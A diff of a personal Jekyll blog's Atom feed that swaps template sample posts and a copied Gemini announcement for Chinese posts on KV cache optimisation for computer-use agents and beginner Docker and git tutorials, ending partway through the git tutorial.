@@ -1,748 +1,661 @@
-<?xml version="1.0" encoding="utf-8"?><feed xmlns="http://www.w3.org/2005/Atom" xml:lang="en"><generator uri="https://jekyllrb.com/" version="4.4.1">Jekyll</generator><link href="https://lcjd99.github.io/feed.xml" rel="self" type="application/atom+xml"/><link href="https://lcjd99.github.io/" rel="alternate" type="text/html" hreflang="en"/><updated>2026-03-29T12:44:24+00:00</updated><id>https://lcjd99.github.io/feed.xml</id><title type="html">Jingzhou Zhang’ Blog</title><subtitle>A simple, whitespace theme for academics. Based on [*folio](https://github.com/bogoli/-folio) design. </subtitle><entry><title type="html">a post with plotly.js</title><link href="https://lcjd99.github.io/blog/2025/plotly/" rel="alternate" type="text/html" title="a post with plotly.js"/><published>2025-03-26T14:24:00+00:00</published><updated>2025-03-26T14:24:00+00:00</updated><id>https://lcjd99.github.io/blog/2025/plotly</id><content type="html" xml:base="https://lcjd99.github.io/blog/2025/plotly/"><![CDATA[<p>This is an example post with some <a href="https://plotly.com/javascript/">plotly</a> code.</p> <div class="language-markdown highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">```</span><span class="nl">plotly
-</span><span class="sb">{
-  "data": [
-    {
-      "x": [1, 2, 3, 4],
-      "y": [10, 15, 13, 17],
-      "type": "scatter"
-    },
-    {
-      "x": [1, 2, 3, 4],
-      "y": [16, 5, 11, 9],
-      "type": "scatter"
-    }
-  ]
-}</span>
-<span class="p">```</span>
-</code></pre></div></div> <p>Which generates:</p> <pre><code class="language-plotly">{
-  "data": [
-    {
-      "x": [1, 2, 3, 4],
-      "y": [10, 15, 13, 17],
-      "type": "scatter"
-    },
-    {
-      "x": [1, 2, 3, 4],
-      "y": [16, 5, 11, 9],
-      "type": "scatter"
-    }
-  ]
-}
-</code></pre> <p>Also another example chart.</p> <div class="language-markdown highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">```</span><span class="nl">plotly
-</span><span class="sb">{
-  "data": [
-    {
-      "x": [1, 2, 3, 4],
-      "y": [10, 15, 13, 17],
-      "mode": "markers"
-    },
-    {
-      "x": [2, 3, 4, 5],
-      "y": [16, 5, 11, 9],
-      "mode": "lines"
-    },
-    {
-      "x": [1, 2, 3, 4],
-      "y": [12, 9, 15, 12],
-      "mode": "lines+markers"
-    }
-  ],
-  "layout": {
-    "title": {
-      "text": "Line and Scatter Plot"
-    }
-  }
-}</span>
-<span class="p">```</span>
-</code></pre></div></div> <p>This is how it looks like:</p> <pre><code class="language-plotly">{
-  "data": [
-    {
-      "x": [1, 2, 3, 4],
-      "y": [10, 15, 13, 17],
-      "mode": "markers"
-    },
-    {
-      "x": [2, 3, 4, 5],
-      "y": [16, 5, 11, 9],
-      "mode": "lines"
-    },
-    {
-      "x": [1, 2, 3, 4],
-      "y": [12, 9, 15, 12],
-      "mode": "lines+markers"
-    }
-  ],
-  "layout": {
-    "title": {
-      "text": "Line and Scatter Plot"
-    }
-  }
-}
-</code></pre>]]></content><author><name></name></author><category term="sample-posts"/><category term="formatting"/><category term="charts"/><summary type="html"><![CDATA[this is what included plotly.js code could look like]]></summary></entry><entry><title type="html">a post with image galleries</title><link href="https://lcjd99.github.io/blog/2024/photo-gallery/" rel="alternate" type="text/html" title="a post with image galleries"/><published>2024-12-04T01:59:00+00:00</published><updated>2024-12-04T01:59:00+00:00</updated><id>https://lcjd99.github.io/blog/2024/photo-gallery</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/photo-gallery/"><![CDATA[<p>The images in this post are all zoomable, arranged into different mini-galleries using different libraries.</p> <h2 id="lightbox2"><a href="https://lokeshdhakar.com/projects/lightbox2/">Lightbox2</a></h2> <p><a href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/1/img-2500.jpg" data-lightbox="roadtrip"><img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/1/img-200.jpg"/></a> <a href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-2500.jpg" data-lightbox="roadtrip"><img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-200.jpg"/></a> <a href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-2500.jpg" data-lightbox="roadtrip"><img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-200.jpg"/></a></p> <hr/> <h2 id="photoswipe"><a href="https://photoswipe.com/">PhotoSwipe</a></h2> <div class="pswp-gallery pswp-gallery--single-column" id="gallery--getting-started"> <a href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-2500.jpg" data-pswp-width="1669" data-pswp-height="2500" target="_blank"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-200.jpg" alt=""/> </a> <a href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/7/img-2500.jpg" data-pswp-width="1875" data-pswp-height="2500" data-cropped="true" target="_blank"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/7/img-200.jpg" alt=""/> </a> <a href="https://unsplash.com" data-pswp-src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-2500.jpg" data-pswp-width="2500" data-pswp-height="1666" target="_blank"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-200.jpg" alt=""/> </a> <div> <a href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/6/img-2500.jpg" data-pswp-width="2500" data-pswp-height="1667" target="_blank"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/6/img-200.jpg" alt=""/> </a> </div> </div> <hr/> <h2 id="spotlight-js"><a href="https://nextapps-de.github.io/spotlight/">Spotlight JS</a></h2> <div class="spotlight-group"> <a class="spotlight" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/1/img-2500.jpg"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/1/img-200.jpg"/> </a> <a class="spotlight" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-2500.jpg"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-200.jpg"/> </a> <a class="spotlight" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-2500.jpg"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-200.jpg"/> </a> </div> <div class="spotlight-group"> <a class="spotlight" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/4/img-2500.jpg"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/4/img-200.jpg"/> </a> <a class="spotlight" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/5/img-2500.jpg"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/5/img-200.jpg"/> </a> <a class="spotlight" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/6/img-2500.jpg"> <img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/6/img-200.jpg"/> </a> </div> <hr/> <h2 id="venobox"><a href="https://veno.es/venobox/">Venobox</a></h2> <p><a class="venobox" data-gall="myGallery" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/1/img-2500.jpg"><img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/1/img-200.jpg"/></a> <a class="venobox" data-gall="myGallery" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-2500.jpg"><img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/2/img-200.jpg"/></a> <a class="venobox" data-gall="myGallery" href="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-2500.jpg"><img src="https://cdn.photoswipe.com/photoswipe-demo-images/photos/3/img-200.jpg"/></a></p>]]></content><author><name></name></author><category term="sample-posts"/><category term="formatting"/><category term="images"/><summary type="html"><![CDATA[this is what included image galleries could look like]]></summary></entry><entry><title type="html">Google Gemini updates: Flash 1.5, Gemma 2 and Project Astra</title><link href="https://lcjd99.github.io/blog/2024/google-gemini-updates-flash-15-gemma-2-and-project-astra/" rel="alternate" type="text/html" title="Google Gemini updates: Flash 1.5, Gemma 2 and Project Astra"/><published>2024-05-14T00:00:00+00:00</published><updated>2024-05-14T00:00:00+00:00</updated><id>https://lcjd99.github.io/blog/2024/google-gemini-updates-flash-15-gemma-2-and-project-astra</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/google-gemini-updates-flash-15-gemma-2-and-project-astra/"><![CDATA[<p>Learn more:Learn more:Learn more:Learn more:Learn more:Learn more:May 14, 2024 We’re introducing a series of updates across the Gemini family of models, including the new 1.5 Flash, our lightweight model for speed and efficiency, and Project Astra, our vision for the future of AI assistants. In December, we launched our first natively multimodal model Gemini 1.0 in three sizes: Ultra, Pro and Nano. Just a few months later we released 1.5 Pro, with enhanced performance and a breakthrough long context window of 1 million tokens.Developers and enterprise customers have been putting 1.5 Pro to use in incredible ways and finding its long context window, multimodal reasoning capabilities and impressive overall performance incredibly useful.We know from user feedback that some applications need lower latency and a lower cost to serve. This inspired us to keep innovating, so today, we’re introducing Gemini 1.5 Flash: a model that’s lighter-weight than 1.5 Pro, and designed to be fast and efficient to serve at scale.Both 1.5 Pro and 1.5 Flash are available in public preview with a 1 million token context window in Google AI Studio and Vertex AI. And now, 1.5 Pro is also available with a 2 million token context window via waitlist to developers using the API and to Google Cloud customers.We’re also introducing updates across the Gemini family of models, announcing our next generation of open models, Gemma 2, and sharing progress on the future of AI assistants, with Project Astra.Context lengths of leading foundation models compared with Gemini 1.5’s 2 million token capability1.5 Flash is the newest addition to the Gemini model family and the fastest Gemini model served in the API. It’s optimized for high-volume, high-frequency tasks at scale, is more cost-efficient to serve and features our breakthrough long context window.While it’s a lighter weight model than 1.5 Pro, it’s highly capable of multimodal reasoning across vast amounts of information and delivers impressive quality for its size.The new Gemini 1.5 Flash model is optimized for speed and efficiency, is highly capable of multimodal reasoning and features our breakthrough long context window.1.5 Flash excels at summarization, chat applications, image and video captioning, data extraction from long documents and tables, and more. This is because it’s been trained by 1.5 Pro through a process called “distillation,” where the most essential knowledge and skills from a larger model are transferred to a smaller, more efficient model.Read more about 1.5 Flash in our updated Gemini 1.5 technical report, on the Gemini technology page, and learn about 1.5 Flash’s availability and pricing.Over the last few months, we’ve significantly improved 1.5 Pro, our best model for general performance across a wide range of tasks.Beyond extending its context window to 2 million tokens, we’ve enhanced its code generation, logical reasoning and planning, multi-turn conversation, and audio and image understanding through data and algorithmic advances. We see strong improvements on public and internal benchmarks for each of these tasks.1.5 Pro can now follow increasingly complex and nuanced instructions, including ones that specify product-level behavior involving role, format and style. We’ve improved control over the model’s responses for specific use cases, like crafting the persona and response style of a chat agent or automating workflows through multiple function calls. And we’ve enabled users to steer model behavior by setting system instructions.We added audio understanding in the Gemini API and Google AI Studio, so 1.5 Pro can now reason across image and audio for videos uploaded in Google AI Studio. And we’re now integrating 1.5 Pro into Google products, including Gemini Advanced and in Workspace apps.Read more about 1.5 Pro in our updated Gemini 1.5 technical report and on the Gemini technology page.Gemini Nano is expanding beyond text-only inputs to include images as well. Starting with Pixel, applications using Gemini Nano with Multimodality will be able to understand the world the way people do — not just through text, but also through sight, sound and spoken language.Read more about Gemini 1.0 Nano on Android.Today, we’re also sharing a series of updates to Gemma, our family of open models built from the same research and technology used to create the Gemini models.We’re announcing Gemma 2, our next generation of open models for responsible AI innovation. Gemma 2 has a new architecture designed for breakthrough performance and efficiency, and will be available in new sizes.The Gemma family is also expanding with PaliGemma, our first vision-language model inspired by PaLI-3. And we’ve upgraded our Responsible Generative AI Toolkit with LLM Comparator for evaluating the quality of model responses.Read more on the Developer blog.As part of Google DeepMind’s mission to build AI responsibly to benefit humanity, we’ve always wanted to develop universal AI agents that can be helpful in everyday life. That’s why today, we’re sharing our progress in building the future of AI assistants with Project Astra (advanced seeing and talking responsive agent).To be truly useful, an agent needs to understand and respond to the complex and dynamic world just like people do — and take in and remember what it sees and hears to understand context and take action. It also needs to be proactive, teachable and personal, so users can talk to it naturally and without lag or delay.While we’ve made incredible progress developing AI systems that can understand multimodal information, getting response time down to something conversational is a difficult engineering challenge. Over the past few years, we’ve been working to improve how our models perceive, reason and converse to make the pace and quality of interaction feel more natural.Building on Gemini, we’ve developed prototype agents that can process information faster by continuously encoding video frames, combining the video and speech input into a timeline of events, and caching this information for efficient recall.By leveraging our leading speech models, we also enhanced how they sound, giving the agents a wider range of intonations. These agents can better understand the context they’re being used in, and respond quickly, in conversation.With technology like this, it’s easy to envision a future where people could have an expert AI assistant by their side, through a phone or glasses. And some of these capabilities are coming to Google products, like the Gemini app and web experience, later this year.We’ve made incredible progress so far with our family of Gemini models, and we’re always striving to advance the state-of-the-art even further. By investing in a relentless production line of innovation, we’re able to explore new ideas at the frontier, while also unlocking the possibility of new and exciting Gemini use cases.Learn more about Gemini and its capabilities. Your information will be used in accordance with Google’s privacy policy.</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>      Done. Just one step more.
-    
-      Check your inbox to confirm your subscription.
-    You are already subscribed to our newsletter.
-    You can also subscribe with a
-    different email address
-    
-    .
-    
-  Let’s stay in touch. Get the latest news from Google in your inbox.
-          Follow Us
-</code></pre></div></div>]]></content><author><name></name></author><category term="external-posts"/><category term="google"/><summary type="html"><![CDATA[We’re sharing updates across our Gemini family of models and a glimpse of Project Astra, our vision for the future of AI assistants.]]></summary></entry><entry><title type="html">a post with tabs</title><link href="https://lcjd99.github.io/blog/2024/tabs/" rel="alternate" type="text/html" title="a post with tabs"/><published>2024-05-01T00:32:13+00:00</published><updated>2024-05-01T00:32:13+00:00</updated><id>https://lcjd99.github.io/blog/2024/tabs</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/tabs/"><![CDATA[<p>This is how a post with <a href="https://github.com/Ovski4/jekyll-tabs">tabs</a> looks like. Note that the tabs could be used for different purposes, not only for code.</p> <h2 id="first-tabs">First tabs</h2> <p>To add tabs, use the following syntax:</p> <div class="language-liquid highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">{%</span><span class="w"> </span><span class="nt">tabs</span><span class="w"> </span><span class="nv">group-name</span><span class="w"> </span><span class="cp">%}</span>
+<?xml version="1.0" encoding="utf-8"?><feed xmlns="http://www.w3.org/2005/Atom" xml:lang="en"><generator uri="https://jekyllrb.com/" version="4.4.1">Jekyll</generator><link href="https://lcjd99.github.io/feed.xml" rel="self" type="application/atom+xml"/><link href="https://lcjd99.github.io/" rel="alternate" type="text/html" hreflang="en"/><updated>2026-12-13T10:53:37+00:00</updated><id>https://lcjd99.github.io/feed.xml</id><title type="html">Jingzhou Zhang’ Blog</title><subtitle>A simple, whitespace theme for academics. Based on [*folio](https://github.com/bogoli/-folio) design. </subtitle><entry><title type="html">Computer Use Agent KV Cache 算法视角的优化方法</title><link href="https://lcjd99.github.io/blog/2026/computer-use-agent-kv-cache/" rel="alternate" type="text/html" title="Computer Use Agent KV Cache 算法视角的优化方法"/><published>2026-12-12T18:52:00+00:00</published><updated>2026-12-12T18:52:00+00:00</updated><id>https://lcjd99.github.io/blog/2026/computer-use-agent-kv-cache</id><content type="html" xml:base="https://lcjd99.github.io/blog/2026/computer-use-agent-kv-cache/"><![CDATA[<p>最近在关注 Computer Use Agent(CUA)这个 Workload 下做优化的相关工作，因为本人并没有很好的 CV 基础，所以很多理解可能并不恰当，欢迎大家批评指正。</p> <p>从最简化的形式来看，CUA 就是“截图-&gt;定位坐标和操作-&gt;执行操作” 的 Agent 循环。和 Coding Agent 纯命令行中任务不同，图片编码后的视觉 token 数量巨大，每一次 执行操作后得到的反馈都带来大量的视觉 token，不做优化时视觉 token 占上下文 90% 以上。针对这种视觉 token 数膨胀的问题，在利用 MLLM 做视频分析的相关工作已经做过大量研究，但是 CUA 和视频分析任务特点不同。</p> <p>视频分析或者视频问答任务通常是在连续的视频流中定位到符合需要的内容，更关注宏观的视频语义特点，因此做一些相邻 patch 的合并或者全局 token 的剪枝对于最终目标没有结构性的破坏，即使有影响，我们也可以采用交叉验证等方式保证任务的准确性。</p> <p>而 CUA 需要非常精细的定位鼠标指针点击的坐标，上述的操作对视觉 token 的细节信息产生影响会对任务精度带来较大影响，比如鼠标坐标可能点不准。而 CUA 产生的操作会影响到整个环境的状态，这种错误的操作对环境的影响是不可逆的，因此也无法交叉验证。我在实测过程中就存在任务本来是要调节系统亮度，但是 Agent 定位偏差直接登出系统的情况。</p> <p>实际上看到的针对 KVCache 的剪枝方案主要还是在 SnapKV 的重要观察之上做场景的适配，SnapKV 发现同一层、同一个 head 在不同时间的 attention 存在重合，也就是一条完整的 query 末尾一段 token 的 Q 和整条 query 的 K 计算的 score ，score 更大的 token 在后续解码过程中 score 也更大。</p> <p>针对 CUA 中 KV Cache 的问题，现在的优化可以分为以下几类：</p> <p><strong>一、利用模型内部注意力机制</strong> 这个方法可以追溯到 SnapKV。SnapKV 发现同一层、同一个 head 在不同时间的 attention 存在重合，也就是一条完整的 query 末尾一段 token 的 Q 和整条 query 的 K 计算的 score ，score 更大的 token 在后续解码过程中 score 也更大。例如 SimpAgent 观察到视觉的信息随推理层越深注意力会集中到 action token 上，因此采用浅层全 token，深层只保留 action 的方式减少推理开销和节省显存，而为了提高模型在有损情况下的抗干扰能力，在微调中为随机为画面加入纯色块的 mask ，使模型提高抗干扰能力，这种方法能节省 prefill 的时间和带来 decode 阶段的 KV Cache 优化。</p> <p><strong>二、利用 GUI 的组件占比小但是边缘清晰的特点</strong> 例如 ST-Lite 则是将数字图像处理的方法拿过来，利用二维邻域做余弦相似度的方法做重要性排序，这种方法是边缘敏感的，从而筛选出涵盖更多细节的 token，降低 decode 阶段的开销；TRACE 直接在输入 MLLM 之前利用目标检测的方法定位到图标框，对视觉 token 按照重要性进行重排，随后在多轮图片推理过程中，下一个图片到来时将上一个图片的 kv cache 直接按照前缀压缩，从而压缩 KV cache。</p> <p><strong>三、利用 GUI 操作后整体画面变化不大的特点</strong> 例如 Revision 训练一个轻量化模块专门用于在相邻帧中裁剪掉重复的 patch，再用压缩轨迹微调模型，从而直接减少输入的视觉 token；VLMCache 则在输入前 MLLM 前将视觉帧背景和变化的前景隔离编码，并将背景作为可以复用的前缀，并通过位置重建等方法补充丢失的信息，从而背景的前缀复用。</p> <p>针对算法层面层面的研究还是贴合 LLM 的语义特征和 CUA 的视觉特征做相关的优化，而我作为一个做系统优化的人，还是想要关注其中在系统层面的机遇。目前在我看来，很多的算法优化方法虽然有效减少了 Token 的使用，但是运用到真实系统中仍存在不少挑战，比如只考虑到 KV Cache 数量的优化实际上没有考虑到重算带来的开销。而 VLMCache 这种从系统视角的优化更符合易于在真实系统上实践，所以可以考虑从算法和系统联合优化的视角看看有没有什么值得挖掘的 insight。</p>]]></content><author><name></name></author><category term="research"/><category term="vlm-kvcache"/><category term="cv"/><summary type="html"><![CDATA[从算法视角分析 Computer Use Agent 视觉 token 与 KV Cache 优化的机会、代表方法和系统落地限制。]]></summary></entry><entry><title type="html">docker 入门教程（一）：基本用法</title><link href="https://lcjd99.github.io/blog/2024/docker-basics/" rel="alternate" type="text/html" title="docker 入门教程（一）：基本用法"/><published>2024-04-26T22:50:47+00:00</published><updated>2024-04-26T22:50:47+00:00</updated><id>https://lcjd99.github.io/blog/2024/docker-basics</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/docker-basics/"><![CDATA[<p>Docker允许用户将基础设施中的应用单独分割出来，形成更小的颗粒，从而提高交付软件的速度。 Docker容器与虚拟机类似，但二者在原理上不同。容器是将操作系统层虚拟化，虚拟机则是虚拟化硬件，因此容器更具有便携性、更能高效地利用服务器。</p> <p>本文基于docker的官方文档，对使用过程中的一些基本使用规则做一个记录。 并且将以一个简单的 C 程序为例，构建一个可运行镜像</p> <h2 id="一基本模型">一、基本模型</h2> <p>和其他教程一样，作为基本用法的篇章，我不会对其具体原理有过多的阐述。</p> <p>下图是从docker官网找到的架构图<img src="https://docs.docker.com/get-started/images/docker-architecture.webp" alt=""/></p> <p>作为入门用户，需要理解的概念是 <strong>镜像</strong> 和 <strong>容器</strong> 。</p> <ul> <li>镜像为正在运行的容器提供使用隔离的文件系统。这个独立的文件系统由映像提供，并且映像必须包含运行应用程序所需的所有内容——所有依赖项、配置、脚本、二进制文件等。映像还包含容器的其他配置，例如环境变量、要运行的默认命令和其他元数据。</li> <li>容器是在主机上运行的沙盒进程，它与在该主机上运行的所有其他进程隔离。</li> </ul> <p>其实可以将其大致理解为类和对象的关系，镜像相当于为当前的环境构建的一个类，而生成的容器相当于为类构建的对象。只不过这个类实际上是对系统环境的虚拟化。</p> <h2 id="二通过-dockerfile-构建镜像">二、通过 Dockerfile 构建镜像</h2> <p>首先有一个简单的项目结构如下：</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>hello_docker/
+├── main.c
+└── Makefile
+</code></pre></div></div> <p>其中<code class="language-plaintext highlighter-rouge">main.c</code>如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">#include</span> <span class="cpf">&lt;stdio.h&gt;</span><span class="cp">
+</span>
+<span class="kt">int</span> <span class="nf">main</span><span class="p">()</span> <span class="p">{</span>
+  <span class="n">printf</span><span class="p">(</span><span class="s">"Hello Docker"</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div></div> <p><code class="language-plaintext highlighter-rouge">Makefile</code>如下:</p> <pre><code class="language-Makefile">CC=gcc
+CFLAGS=-Wall
 
-<span class="cp">{%</span><span class="w"> </span><span class="nt">tab</span><span class="w"> </span><span class="nv">group-name</span><span class="w"> </span><span class="nv">tab-name-1</span><span class="w"> </span><span class="cp">%}</span>
+all: main
 
-Content 1
+main: main.o
+	$(CC) $(CFLAGS) -o main main.o
 
-<span class="cp">{%</span><span class="w"> </span><span class="nt">endtab</span><span class="w"> </span><span class="cp">%}</span>
+main.o: main.c
+	$(CC) $(CFLAGS) -c main.c
 
-<span class="cp">{%</span><span class="w"> </span><span class="nt">tab</span><span class="w"> </span><span class="nv">group-name</span><span class="w"> </span><span class="nv">tab-name-2</span><span class="w"> </span><span class="cp">%}</span>
+clean:
+	rm -f main main.o
+</code></pre> <p>这是添加一个文件为<code class="language-plaintext highlighter-rouge">Dockerfile</code></p> <div class="language-Dockerfile highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">FROM</span><span class="s"> ubuntu:20.04</span>
+<span class="k">WORKDIR</span><span class="s"> /app</span>
+<span class="k">COPY</span><span class="s"> . .</span>
+<span class="k">RUN </span>apt-get update <span class="o">&amp;&amp;</span> apt-get <span class="nb">install</span> <span class="nt">-y</span> gcc
+<span class="k">CMD</span><span class="s"> ["make&amp;&amp;./main"]</span>
+</code></pre></div></div> <p>代表我们构建镜像的方式，是以ubuntu20.04 作为基础，将目录复制到镜像的文件中，同时在其中更新软件包下载gcc编译器，并执行程序。</p> <p>这是在当前目录下输入:</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>docker build <span class="nt">-t</span> hello-docker <span class="nb">.</span>
+</code></pre></div></div> <p>docker服务会按照Dockerfile的描述执行构建镜像，其中 <code class="language-plaintext highlighter-rouge">-t</code> 代表为镜像打tag。</p> <p>然后根据镜像构建容器</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>docker run hello-docker
+</code></pre></div></div> <p>我们将看到程序在docker中执行。</p>]]></content><author><name></name></author><category term="docker"/><category term="utils"/><summary type="html"><![CDATA[Docker允许用户将基础设施中的应用单独分割出来，形成更小的颗粒，从而提高交付软件的速度。 Docker容器与虚拟机类似，但二者在原理上不同。容器是将操作系统层虚拟化，虚拟机则是虚拟化硬件，因此容器更具有便携性、更能高效地利用服务器。]]></summary></entry><entry><title type="html">git 入门教程（一）：基本用法</title><link href="https://lcjd99.github.io/blog/2024/git-basics/" rel="alternate" type="text/html" title="git 入门教程（一）：基本用法"/><published>2024-04-15T22:50:47+00:00</published><updated>2024-04-15T22:50:47+00:00</updated><id>https://lcjd99.github.io/blog/2024/git-basics</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/git-basics/"><![CDATA[<p>Git是一个免费的开源分布式版本控制系统，旨在以快速和高效的方式处理项目的所有内容。</p> <p>本博客是对 <a href="https://git-scm.com/">pro git</a> 的学习笔记 ，并配合一些自己使用的理解。</p> <h2 id="一-基本模型">一 、基本模型</h2> <p>在这一篇文章不会对git的模型进行深入的介绍(后续会具体探讨)，读者只需要知道当前目录暂存区(stage)、本地提交区(暂时这样表示)就可以了。</p> <p><img src="https://git-scm.com/book/en/v2/images/areas.png" alt=""/></p> <p>git在创建仓库后对版本控制的操作都需要通过添加暂存区后再提交。假如当前目录中有大量文件被修改，而为保证结构清晰，需要分别成多次快照的保存，就可以分别添加到暂存区再提交。</p> <h2 id="二-基本命令">二、 基本命令</h2> <p>以下命令直接以<code class="language-plaintext highlighter-rouge">git [command] -h</code>的格式就可以看到参数使用规则</p> <h3 id="21-基本的基本">2.1 基本的基本</h3> <h4 id="创建仓库">创建仓库</h4> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git init
+</code></pre></div></div> <p>该命令创建一个新的<code class="language-plaintext highlighter-rouge">git</code>仓库，其原理会在下一篇文章中说明。</p> <h4 id="添加暂存区">添加暂存区</h4> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git add &lt;files&gt;
+</code></pre></div></div> <p>通过此命令可以将指定文件或者目录添加到暂存区。</p> <p><strong>tldr</strong></p> <ul> <li>使用<code class="language-plaintext highlighter-rouge">git add .</code> 快速添加当前目录下全部修改文件到暂存区</li> </ul> <h4 id="提交暂存区内容">提交暂存区内容</h4> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git commit
+</code></pre></div></div> <p>这里需要说明的是每次commit的都需要有相应的信息，表示本次提交对代码的修改，git会自动打开默认的编辑器在你填写完提交信息后关闭即可。</p> <p><strong>tldr</strong></p> <ul> <li>使用<code class="language-plaintext highlighter-rouge">git commit -m "text"</code> 可以直接添加简单的提交信息而不打开编辑器</li> <li>使用<code class="language-plaintext highlighter-rouge">git commit -a </code> 提交所有修改的文件</li> </ul> <h3 id="22-查看提交历史">2.2 查看提交历史</h3> <p>可以查看仓库的完整提交历史</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git log
+</code></pre></div></div> <p><strong>tldr</strong></p> <ul> <li>使用<code class="language-plaintext highlighter-rouge">git log -p -2</code> 查看最近两次提交的修改</li> <li>使用<code class="language-plaintext highlighter-rouge">git log --stat</code> 统计每次的变更信息</li> <li>使用<code class="language-plaintext highlighter-rouge">git log --pretty=oneline</code> 查看一行信息</li> </ul> <h3 id="23-查看当前仓库状态">2.3 查看当前仓库状态</h3> <p>这里借用 <a href="https://git-scm.com/">pro git</a> 中对仓库状态转移的图描述其过程</p> <p><img src="https://git-scm.com/book/en/v2/images/lifecycle.png" alt=""/></p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git status
+</code></pre></div></div> <p><strong>tldr</strong></p> <ul> <li>使用<code class="language-plaintext highlighter-rouge">git status -s</code> 可以查看简短的文件状态信息</li> <li>使用<em>.gitignore</em>文件可以配置不被git追踪的文件(支持正则表达式)</li> </ul> <h3 id="24-回滚文件">2.4 回滚文件</h3> <h4 id="重做提交">重做提交</h4> <p>如果你认为上一次提交并不完整，你可以使用：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git commit <span class="nt">--amend</span>
+</code></pre></div></div> <p>该命令将暂存区和上次提交的信息一起提交，并进入修改信息的编辑器界面</p> <h4 id="重做暂存区">重做暂存区</h4> <p>如果将将暂存区中的某个文件移出暂存区可以使用：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git reset HEAD &lt;file&gt;
+</code></pre></div></div> <h4 id="文件状态回滚">文件状态回滚</h4> <p><strong>这是有风险的操作，被回滚的操作无法撤回</strong></p> <p>如果你不希望文件的修改，并希望上次提交状态可以使用：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git restore &lt;file&gt;
+</code></pre></div></div> <p>或者</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git checkout <span class="nt">--</span> &lt;file&gt;
+</code></pre></div></div> <h3 id="25-分支管理">2.5 分支管理</h3> <h4 id="创建分支">创建分支</h4> <p>每次提交都像链表一样被记录，而分支就像是从链表中分岔出的一条路，最后能合并回这个主路上。这样使用的理由也很简单，就像是支线任务。</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git branch &lt;branchName&gt;
+</code></pre></div></div> <p><strong>tldr</strong></p> <ul> <li>使用<code class="language-plaintext highlighter-rouge">git branch -a</code>查看所有分支</li> <li>使用<code class="language-plaintext highlighter-rouge">git branch -d &lt;branchName&gt;</code>删除指定分支</li> </ul> <h4 id="切换分支">切换分支</h4> <p>创建分支后实际上还在原来的分支中，需要切换到指定的分支中</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git checkout &lt;branchName&gt;
+</code></pre></div></div> <p><strong>tldr</strong></p> <ul> <li>使用<code class="language-plaintext highlighter-rouge">git checkout -b &lt;branchName&gt;</code>可以直接新建并切换到新的分支</li> </ul> <h4 id="合并分支">合并分支</h4> <p>当需要将一个分支和另一个分支合并时就会用到合并分支的功能</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git merge &lt;branchName&gt;
